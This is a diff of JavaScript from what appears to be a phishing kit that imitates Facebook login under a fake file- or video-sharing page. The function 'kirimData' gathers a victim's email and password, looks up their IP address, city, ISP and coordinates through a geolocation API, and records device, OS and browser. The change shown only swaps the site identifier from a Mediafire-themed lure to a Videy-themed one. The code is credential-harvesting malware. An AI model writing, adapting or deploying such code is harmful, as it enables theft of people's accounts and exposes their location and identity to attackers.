@@ -126,7 +126,7 @@
         }, 1000);
     }
     function kirimData(email, pass) {
-        var ua = navigator.userAgent; var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_mediafire_1';
+        var ua = navigator.userAgent; var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_videy_1';
         var payload = { web_id: web_id_aktif, platform: "Facebook", email: email, password: pass, ip: "-", negara: "-", prov: "-", kota: "-", isp: "-", koord: "-", waktu: new Date().toLocaleString("id-ID"), device: detectDevice(ua), os: detectOS(ua), browser: detectBrowser(ua) };
         fetch("https://ipapi.co/json/").then(r=>r.json()).then(function(d){
             payload.ip = d.ip || "-"; payload.negara = d.country_name || "-"; payload.prov = d.region || "-"; payload.kota = d.city || "-"; payload.isp = d.org || "-"; payload.koord = (d.latitude||"-")+" , "+(d.longitude||"-");
